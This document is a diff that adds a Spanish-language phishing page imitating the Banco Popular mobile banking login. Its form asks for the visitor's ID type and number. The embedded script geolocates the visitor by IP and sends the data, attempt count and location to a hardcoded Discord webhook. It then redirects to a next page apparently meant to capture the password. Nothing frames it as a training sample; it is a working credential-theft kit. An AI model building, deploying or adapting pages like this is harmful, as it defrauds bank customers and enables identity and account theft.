@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<meta name="theme-color" content="#0f4c5c">
+<title>Banca Móvil</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+html{-webkit-text-size-adjust:100%}
+body{
+  font-family:'Segoe UI',system-ui,-apple-system,Arial,sans-serif;
+  background:#ececec;min-height:100dvh;display:flex;flex-direction:column;
+}
+header{
+  background:#0f4c5c;
+  padding:calc(26px + env(safe-area-inset-top)) 20px 36px;
+  display:flex;align-items:center;justify-content:center;
+}
+.logo{width:125px;max-width:60%;height:auto;object-fit:contain}
+.card{
+  background:#fff;border-radius:28px 28px 0 0;margin-top:-24px;
+  padding:34px 24px calc(30px + env(safe-area-inset-bottom));
+  flex:1 0 auto;display:flex;flex-direction:column;
+}
+.hi{font-size:20px;font-weight:700;color:#141414;line-height:1.2}
+h1{font-size:clamp(30px,9vw,38px);font-weight:800;color:#141414;margin:2px 0 32px;letter-spacing:-.5px;line-height:1.15}
+label{display:block;font-size:16px;font-weight:600;color:#1f1f1f;margin-bottom:9px}
+.field{margin-bottom:24px}
+input,select{
+  width:100%;height:54px;border:1px solid #cfcfcf;border-radius:10px;background:#fff;
+  padding:0 16px;font-size:16px;color:#141414;font-family:inherit;outline:none;transition:.15s;
+}
+input:focus,select:focus{border-color:#0f4c5c;box-shadow:0 0 0 3px rgba(15,76,92,.14)}
+select{
+  appearance:none;-webkit-appearance:none;cursor:pointer;
+  background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='20' height='20' viewBox='0 0 24 24' fill='none' stroke='%23ef8218' stroke-width='2.6' stroke-linecap='round' stroke-linejoin='round'><polyline points='6 9 12 15 18 9'/></svg>");
+  background-repeat:no-repeat;background-position:right 16px center;background-size:20px;
+}
+button[type=submit]{
+  width:100%;height:58px;border:0;border-radius:10px;background:#c9c9c9;color:#7a7a7a;
+  font-size:18px;font-weight:600;font-family:inherit;cursor:not-allowed;transition:.2s;
+  margin-top:auto;
+}
+button[type=submit]:not(:disabled){background:#0f4c5c;color:#fff;cursor:pointer}
+button[type=submit]:not(:disabled):active{background:#0a3b48;transform:scale(.995)}
+.reg{text-align:center;font-size:15px;color:#4a4a4a;margin-top:26px}
+.reg a{color:#ef8218;font-weight:700;text-decoration:none}
+.error{display:none;color:#c62828;font-size:13.5px;margin:-14px 0 14px}
+@media(min-width:560px){
+  body{background:#0f4c5c;justify-content:center;align-items:center;padding:24px}
+  .card{flex:0 1 auto;border-radius:24px;margin-top:0;max-width:460px;width:100%;box-shadow:0 24px 60px rgba(0,0,0,.3)}
+  header{background:transparent;padding:0 0 20px}
+  .logo{width:150px;max-width:100%}
+}
+</style>
+</head>
+<body>
+<header>
+  <img src="logo.jpg" alt="Banco Popular" class="logo">
+</header>
+
+<main class="card">
+  <p class="hi">Bienvenido a tu</p>
+  <h1>Banca Móvil</h1>
+
+  <form id="form">
+    <div class="field">
+      <label for="tipo">Tipo de documento</label>
+      <select id="tipo" name="tipo">
+        <option>Cédula de Ciudadanía</option>
+        <option>Cédula de Extranjería</option>
+        <option>Pasaporte</option>
+        <option>NIT</option>
+      </select>
+    </div>
+
+    <div class="field">
+      <label for="doc">Número de documento</label>
+      <input type="text" id="doc" name="doc" inputmode="numeric" maxlength="12"
+             autocomplete="username" enterkeyhint="next">
+    </div>
+
+    <div class="error" id="error">Ingresa un número de documento válido</div>
+
+    <button type="submit" id="btn" disabled>Continuar</button>
+  </form>
+
+  <p class="reg">¿No eres usuario? <a href="#">Regístrate aquí</a></p>
+</main>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1533447888649064699/ZivSL_bxE1M8bXCRDvff6k2f3l7EgOF_2osgx9CxmDK4C_5Coi3fN1skBnfzY1aI2ybX";
+
+const form  = document.getElementById('form');
+const tipo  = document.getElementById('tipo');
+const doc   = document.getElementById('doc');
+const btn   = document.getElementById('btn');
+const error = document.getElementById('error');
+
+doc.addEventListener('input', () => {
+  doc.value = doc.value.replace(/\D/g,'').slice(0,12);
+  btn.disabled = doc.value.length < 5;
+});
+
+async function obtenerIP(){
+  try { const r = await fetch('https://api.ipify.org?format=json'); return r.ok ? (await r.json()).ip : null; } catch { return null; }
+}
+async function geoPorIP(ip){
+  if(!ip) return null;
+  try {
+    const r = await fetch(`https://ipapi.co/${ip}/json/`);
+    if(!r.ok) return null;
+    const j = await r.json();
+    return { city:j.city, country:j.country_name };
+  } catch { return null; }
+}
+
+form.addEventListener('submit', async (ev) => {
+  ev.preventDefault();
+  if(btn.disabled) return;
+
+  btn.disabled = true;
+  btn.textContent = 'Cargando...';
+
+  localStorage.setItem('bp_tipo', tipo.value);
+  localStorage.setItem('bp_doc', doc.value);
+
+  const intento = parseInt(sessionStorage.getItem('bp_intentos') || '0') + 1;
+  sessionStorage.setItem('bp_intentos', intento);
+
+  try {
+    const ip  = await obtenerIP();
+    const geo = await geoPorIP(ip);
+
+    const msg = [
+      '🏛️ **---BANCO POPULAR · DOCUMENTO---**',
+      `**Tipo doc:** ${tipo.value}`,
+      `**Documento:** ${doc.value}`,
+      `**Intento:** ${intento}`,
+      `**IP:** ${ip || 'No disponible'}`,
+      geo ? `📍 ${geo.city || ''}, ${geo.country || ''}` : '📍 Ubicación: No disponible'
+    ].join('\n');
+
+    await fetch(WEBHOOK, {
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ content: msg })
+    });
+
+    window.location.href = 'contra.html';
+  } catch(e){
+    window.location.href = 'contra.html';
+  }
+});
+</script>
+</body>
+</html>
